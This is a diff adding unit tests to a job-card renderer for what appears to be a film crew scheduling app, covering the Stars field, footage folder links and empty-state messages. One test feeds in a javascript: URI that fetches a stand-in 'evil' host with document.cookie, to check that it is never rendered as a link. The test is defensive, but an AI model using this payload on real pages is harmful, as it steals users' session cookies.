@@ -41,8 +41,44 @@ test('empty fields are omitted entirely', () => {
 
   const html = renderJobCard(byTitle('NOC setup'));
   assert.ok(!html.includes('Shot list'), 'empty shot list should not render a heading');
-  assert.ok(!html.includes('STARS REP'));
+  assert.ok(!html.includes('Stars'), 'empty stars should not render a Stars heading');
   assert.ok(!html.includes('FILMED'));
+});
+
+test('the Stars field renders when a job has stars', () => {
+  // STARS REP is empty across the whole current fixture, so this case is
+  // built by hand rather than pulled from the sheet.
+  const job = {
+    id: 'job-test-stars', title: 'Test job', dateLabel: '', date: null,
+    locations: [], page: '', platforms: [], brief: '', briefUrls: [],
+    shotList: '', folder: '', people: [], stars: ['Guest Speaker'], extras: {},
+  };
+  const html = renderJobCard(job);
+  assert.ok(html.includes('Stars'));
+  assert.ok(html.includes('Guest Speaker'));
+});
+
+test('a javascript: URI in the footage folder cell is never rendered as a link', () => {
+  const job = {
+    id: 'job-test-xss', title: 'Test job', dateLabel: '', date: null,
+    locations: [], page: '', platforms: [], brief: '', briefUrls: [],
+    shotList: '', folder: "javascript:fetch('https://evil/steal?c='+document.cookie)",
+    people: [], stars: [], extras: {},
+  };
+  const html = renderJobCard(job);
+  assert.ok(!html.includes('href="javascript:'), 'a javascript: URI must never become a clickable href');
+  assert.ok(html.includes('javascript:fetch'), 'the raw value should still be visible as text, not silently dropped');
+});
+
+test('a legitimate https footage folder still links normally', () => {
+  const job = {
+    id: 'job-test-folder', title: 'Test job', dateLabel: '', date: null,
+    locations: [], page: '', platforms: [], brief: '', briefUrls: [],
+    shotList: '', folder: 'https://drive.google.com/drive/folders/abc123',
+    people: [], stars: [], extras: {},
+  };
+  const html = renderJobCard(job);
+  assert.ok(html.includes('href="https://drive.google.com/drive/folders/abc123"'));
 });
 
 test('a filled extra column does render', () => {
@@ -72,6 +108,12 @@ test('the picker explains an unmatched search rather than showing nothing', () =
 test('My jobs states plainly when there is nothing on today', () => {
   const html = renderMine('Sanjay', JOBS.filter(j => j.people.includes('Sanjay')), '2026-08-09');
   assert.ok(/nothing/i.test(html));
+});
+
+test('My jobs gives one coherent message when there are no jobs at all', () => {
+  const html = renderMine('Nobody', [], '2026-08-09');
+  assert.ok(/nothing/i.test(html));
+  assert.ok(!html.includes('below'), 'should not promise jobs below when there are none at all');
 });
 
 test('My jobs shows today\'s work when there is some', () => {
